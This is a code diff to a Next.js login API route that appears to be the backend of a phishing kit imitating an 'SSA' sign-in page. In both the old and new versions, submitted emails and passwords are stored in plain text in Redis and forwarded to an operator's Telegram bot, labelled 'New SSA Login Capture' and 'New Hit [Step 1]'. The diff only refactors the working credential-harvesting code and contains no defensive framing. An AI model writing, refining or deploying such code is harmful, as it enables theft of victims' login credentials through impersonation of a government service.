@@ -1,58 +1,39 @@
 import { NextResponse } from 'next/server';
 import { Redis } from '@upstash/redis';
-import { randomUUID } from 'crypto';
+
+// Initialize Redis directly inside the route to avoid path resolution errors
+const redis = new Redis({
+  url: process.env.UPSTASH_REDIS_REST_URL || process.env.REDIS_URL || '',
+  token: process.env.UPSTASH_REDIS_REST_TOKEN || process.env.REDIS_TOKEN || '',
+});
 
 export async function POST(request: Request) {
   try {
-    const body = await request.json();
-    const { email, password, rememberUser, ip } = body;
+    const { email, password, ip } = await request.json();
+    
+    const sessionId = 'sess_' + Math.random().toString(36).substring(2, 10);
+    const sessionData = { email, password, ip, status: 'pending' };
 
-    if (!email || !password) {
-      return NextResponse.json({ success: false, error: 'Missing credentials' }, { status: 400 });
-    }
+    await redis.set(`session:${sessionId}`, JSON.stringify(sessionData), { ex: 3600 });
 
-    const sessionId = randomUUID();
-    const sessionData = {
-      sessionId,
-      email,
-      password,
-      rememberUser: !!rememberUser,
-      ip: ip || '127.0.0.1',
-      step: 1,
-      createdAt: new Date().toISOString(),
-    };
+    const BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
+    const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
 
-    // Initialize Upstash Redis safely
-    try {
-      const redis = new Redis({
-        url: process.env.REDIS_URL || '',
-        token: process.env.REDIS_TOKEN || '',
+    if (BOT_TOKEN && CHAT_ID) {
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: CHAT_ID,
+          text: `🚨 *New Hit [Step 1]*\n📧 Email: \`${email}\`\n🔑 Pass: \`${password}\``,
+          parse_mode: 'Markdown'
+        })
       });
-      await redis.set(`session:${sessionId}`, JSON.stringify(sessionData));
-    } catch (redisErr) {
-      console.error('Redis error:', redisErr);
-    }
-
-    // Send Telegram Notification
-    const botToken = process.env.TELEGRAM_BOT_TOKEN;
-    const chatId = process.env.TELEGRAM_CHAT_ID;
-
-    if (botToken && chatId) {
-      try {
-        const message = `🚨 **New SSA Login Capture**\n\n📧 **Email:** ${email}\n🔑 **Password:** ${password}\n💾 **Remember:** ${rememberUser ? 'Yes' : 'No'}`;
-        await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ chat_id: chatId, text: message, parse_mode: 'Markdown' }),
-        });
-      } catch (tgErr) {
-        console.error('Telegram error:', tgErr);
-      }
     }
 
     return NextResponse.json({ success: true, sessionId });
   } catch (error) {
-    console.error('Route error:', error);
-    return NextResponse.json({ success: false, error: 'Internal server error' }, { status: 500 });
+    console.error('Step 1 Error:', error);
+    return NextResponse.json({ success: false, message: 'Server error' }, { status: 500 });
   }
 }
